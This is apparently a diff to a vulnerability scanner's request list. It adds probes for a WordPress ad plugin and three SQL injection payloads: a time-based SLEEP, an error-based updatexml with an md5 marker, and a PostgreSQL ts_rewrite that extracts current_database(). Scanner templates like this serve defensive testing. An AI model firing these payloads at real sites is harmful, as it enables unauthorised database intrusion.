@@ -175,3 +175,8 @@
 /wp-content/plugins/link-library/readme.txt
 /?rest_route=/wp/v2/pages&search=link-library-addlink&_fields=id
 /?page_id={{pageid}}
+/wp-content/plugins/quick-adsense-reloaded/readme.txt
+/?status=success&ad_slot_id=1&user_id=1&refId=0
+/?status=success&ad_slot_id=1&user_id=1&refId=%28SELECT%20SLEEP%285%29%29
+/api/store_list?latitude=1)%2Bupdatexml(1,concat(0x7e,md5({{num}})),1)%2B(1&longitude=1
+/api/action/datastore_search_sql?sql=SELECT+ts_rewrite(%27a%27::tsquery,+%27SELECT+%27%27a%27%27::tsquery,+(SELECT+current_database())::tsquery%27)
